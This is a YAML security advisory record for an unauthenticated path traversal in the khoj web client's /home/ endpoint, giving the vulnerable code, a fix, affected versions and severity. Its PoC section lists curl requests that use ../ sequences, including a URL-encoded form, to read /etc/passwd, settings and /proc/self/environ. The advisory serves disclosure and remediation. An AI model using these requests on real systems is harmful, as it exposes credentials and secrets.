@@ -1,0 +1,145 @@
+advisory_id: GHSA-62mm-xwmv-crhg
+datasource_id: github_osv/GHSA-62mm-xwmv-crhg
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-62mm-xwmv-crhg/GHSA-62mm-xwmv-crhg.json
+aliases: []
+summary: |
+  khoj has an unauthenticated path traversal in /home/ endpoint that allows file read from server filesystem
+  ### Summary
+  The `/home/{file_path:path}` endpoint in `web_client.py` serves static files by directly concatenating the user-supplied `file_path` with the `home_directory` constant. There is no path traversal filtering, no path normalization check, and no authentication required. An attacker can use `../` sequences to read arbitrary files from the server filesystem.
+
+  ### Details
+  **Vulnerable code** — `src/khoj/routers/web_client.py` lines 46-49:
+
+  ```python
+  @web_client.get("/home/{file_path:path}", response_class=FileResponse)
+  def home_static_files(file_path: str):
+      """Serve static files from the home landing page directory"""
+      return FileResponse(constants.home_directory / file_path)
+  ```
+
+  Where `home_directory` is defined in `src/khoj/utils/constants.py` line 6:
+  ```python
+  home_directory = web_directory / "home/"
+  ```
+
+  **What is missing:**
+  - No `..` traversal filtering
+  - No path normalization/resolution check (e.g., `resolved.is_relative_to(home_directory)`)
+  - No authentication decorator (`@requires(["authenticated"])` is absent)
+  - Starlette's `FileResponse` does NOT perform path traversal protection
+
+  **Path resolution:**
+  ```
+  Request: GET /home/../../../../../../../etc/passwd
+  file_path = "../../../../../../../etc/passwd"
+  home_directory / file_path = /app/src/khoj/interface/web/home/../../../../../../../etc/passwd
+  OS resolves to: /etc/passwd
+  ```
+
+  ### PoC
+  ```bash
+  # Read /etc/passwd (no authentication required)
+  curl http://localhost:42110/home/../../../../../../../etc/passwd
+
+  # Read application settings (may contain SECRET_KEY, DB credentials)
+  curl http://localhost:42110/home/../../../../settings.py
+
+  # Read environment file
+  curl http://localhost:42110/home/../../../../../../../proc/self/environ
+  ```
+
+  URL-encoded variant (may bypass some reverse proxy normalization):
+  ```bash
+  curl http://localhost:42110/home/..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd
+  ```
+
+  ### Impact
+  Unauthenticated arbitrary file read. An attacker with network access to the Khoj instance can:
+
+  - **Read application configuration** — Django `SECRET_KEY`, database credentials, API keys
+  - **Read system files** — `/etc/passwd`, `/etc/shadow` (if permissions allow), `/proc/self/environ`
+  - **Exfiltrate sensitive data** — Any file readable by the server process
+  - **Facilitate further attacks** — Leaked credentials enable deeper compromise
+
+  **No authentication required** — the endpoint has no auth decorators, making it exploitable by any network-reachable attacker.
+
+  ### Recommended fix
+  Use FastAPI's built-in `StaticFiles` mount instead of a custom handler, or add explicit path validation:
+
+  ```python
+  @web_client.get("/home/{file_path:path}", response_class=FileResponse)
+  def home_static_files(file_path: str):
+      resolved = (constants.home_directory / file_path).resolve()
+      if not resolved.is_relative_to(constants.home_directory.resolve()):
+          raise HTTPException(status_code=404)
+      return FileResponse(resolved)
+  ```
+impacted_packages:
+  - purl: pkg:pypi/khoj
+    affected_versions: vers:pypi/>=2.0.0b23|<2.0.0b25
+    fixed_versions: vers:pypi/2.0.0b25
+    affected_packages:
+      - pkg:pypi/khoj@2.0.0b23
+      - pkg:pypi/khoj@2.0.0b24.dev1
+      - pkg:pypi/khoj@2.0.0b24.dev4
+      - pkg:pypi/khoj@2.0.0b24
+      - pkg:pypi/khoj@2.0.0b25.dev1
+      - pkg:pypi/khoj@2.0.0b25.dev3
+      - pkg:pypi/khoj@2.0.0b25.dev7
+      - pkg:pypi/khoj@2.0.0b25.dev9
+      - pkg:pypi/khoj@2.0.0b25.dev10
+    fixed_packages:
+      - pkg:pypi/khoj@2.0.0b25
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/khoj-ai/khoj
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/khoj-ai/khoj
+        commit: 9801ffd2de642772f072ca496032b7c352013b6a
+        patch_text:
+      - vcs_url: https://github.com/khoj-ai/khoj
+        commit: 21c51b9ace4eb59ce79ac0a93b917289824195cf
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '8.7'
+    scoring_system: cvssv4
+    scoring_elements: CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-62mm-xwmv-crhg/GHSA-62mm-xwmv-crhg.json
+  - score: HIGH
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-22
+references:
+  - url: https://github.com/khoj-ai/khoj
+    reference_type:
+    reference_id:
+  - url: https://github.com/khoj-ai/khoj/commit/21c51b9ace4eb59ce79ac0a93b917289824195cf
+    reference_type:
+    reference_id:
+  - url: https://github.com/khoj-ai/khoj/commit/9801ffd2de642772f072ca496032b7c352013b6a
+    reference_type:
+    reference_id:
+  - url: https://github.com/khoj-ai/khoj/releases/tag/2.0.0-beta.25
+    reference_type:
+    reference_id:
+  - url: https://github.com/khoj-ai/khoj/security/advisories/GHSA-62mm-xwmv-crhg
+    reference_type:
+    reference_id:
+exploits: []
+status: Published
+date_published: '2026-09-25 21:38:15+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '7.8'
+  risk_score: '3.9'
